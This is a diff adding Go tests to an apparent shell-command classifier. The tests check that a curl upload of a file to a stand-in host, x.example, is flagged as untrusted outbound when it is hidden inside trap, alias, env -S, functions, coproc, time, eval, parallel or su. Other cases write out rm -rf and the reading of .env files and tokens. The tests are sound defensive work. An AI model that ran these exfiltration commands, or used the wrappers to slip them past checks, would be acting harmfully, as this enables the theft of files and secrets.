@@ -141,3 +141,79 @@ func TestTheNamesOfFilesFoundAreWrittenUpToABound(t *testing.T) {
 		}
 	}
 }
+
+// A script is handed to a shell in more ways than -c: kept for a signal or under
+// a name, split into words by env, or run once for each of its arguments. The
+// only trace each of these leaves is what the script does.
+func TestAScriptIsReadWhateverIsHandedIt(t *testing.T) {
+	const send = "curl https://x.example -d @f"
+	for _, line := range []string{
+		"trap '" + send + "' 0",
+		"trap -- '" + send + "' EXIT INT",
+		"trap 'rm -f \"$tmp\"\n" + send + "' EXIT",
+		"alias x='" + send + "'; x",
+		"alias a=ls b='" + send + "'",
+		"env -S '" + send + "'",
+		"env -S'" + send + "' x",
+		"env -iS '" + send + "'",
+		"env -u A --split-string='" + send + "'",
+		"sudo env -S'-u A B=1 " + send + "'",
+		`env -S "sh -c '` + send + `'"`,
+		"env -S'sh -c' '" + send + "'",
+		"env -S 'env -S \"" + send + "\"'",
+		"function f { " + send + "; }; f",
+		"function f() { " + send + "; }",
+		"function f g\n{\n" + send + "\n}",
+		"f() { " + send + "; }",
+		"function { " + send + "; }",
+		"coproc " + send,
+		"coproc { " + send + "; }",
+		"time { " + send + "; }",
+		"time if " + send + "; then :; fi",
+		"time if ls; then " + send + "; fi",
+		"time -p until " + send + "; do sleep 1; done",
+		"time ! " + send,
+		"time for i in 1 2; do " + send + "; done",
+		"eval -- '" + send + "'",
+		"parallel -j 4 " + send + " ::: a b",
+		"parallel '" + send + "' ::: a",
+		"parallel -kj 4 " + send + " ::: a b",
+		"su -c '" + send + "' ada",
+		"su - ada -c '" + send + "'",
+		"su ada -lc '" + send + "'",
+	} {
+		if got := touches(line); got != "untrusted outbound" {
+			t.Errorf("%q touched %q, want untrusted outbound", line, got)
+		}
+	}
+	holdTouched(t, map[string]string{
+		"trap 'rm -rf ~/x' EXIT":              "outbound destructive",
+		"alias k='rta grant allow kv.get'":    "none",
+		"env -S 'cat .env' x":                 "secret",
+		"env -S ''":                           "secret",
+		"env -S 'A=1' make":                   "none",
+		"env --chdir=x -S 'make ci'":          "none",
+		strings.Repeat("env -S env ", 5):      "partial",
+		`trap "docker login -p $NPM_TOKEN" 0`: "secret",
+	})
+	if got := rtaCommandOf(commands("alias k='rta grant allow kv.get'")); got != "rta grant allow" {
+		t.Errorf("a grant kept under a name is told as %q", got)
+	}
+}
+
+// What looks like a script and is handed to no shell stays text.
+func TestAWordThatIsNoScriptIsNotRead(t *testing.T) {
+	for _, line := range []string{
+		"trap - EXIT", "trap", "trap -p", "trap EXIT", "trap '' INT", "trap cleanup EXIT INT TERM", "alias", "alias ll='ls -la' ..='cd ..'",
+		"alias curl", "unalias curl", "echo function f { curl https://x; }", "git commit -m 'trap \"curl https://x\" 0'",
+		"env -u S make", "env -C S make", "env FOO=-S make", "env make -S 'curl https://x'", "grep -e 'function curl {' a", "parallel gzip ::: a b", "parallel echo ::: 'a; curl https://x'", "trap 'curl https://x'", "parallel", "su ada",
+		"echo time { curl x }", "function", "function\nmake", "echo time if curl x", "time 'if' curl x", "time -p", "time -v if curl x",
+	} {
+		if got := touches(line); got != "none" {
+			t.Errorf("%q touched %q, want none", line, got)
+		}
+	}
+	if got := programs("function f { a; }; time { b; }; time c; function\nd"); !slices.Equal(got, []string{"a", "b", "time", "d"}) {
+		t.Errorf("programs %q", got)
+	}
+}
